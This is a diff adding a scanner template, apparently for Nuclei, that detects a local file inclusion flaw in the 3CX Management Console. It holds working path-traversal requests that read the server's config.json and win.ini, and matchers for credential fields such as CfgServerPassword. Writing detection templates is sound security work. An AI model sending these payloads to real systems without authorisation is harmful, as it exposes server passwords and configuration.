@@ -1,0 +1,29 @@
+id: 3cx-management-console
+info:
+  name: 3CX Management Console - Local File Inclusion
+  severity: high
+  tags:
+  - 3cx
+  - lfi
+  - voip
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/Electron/download/windows/..\..\..\Http\webroot\config.json'
+  - '{{BaseURL}}/Electron/download/windows/\windows\win.ini'
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - CfgServerPassword
+    - CfgServerAppName
+  - type: word
+    part: body
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
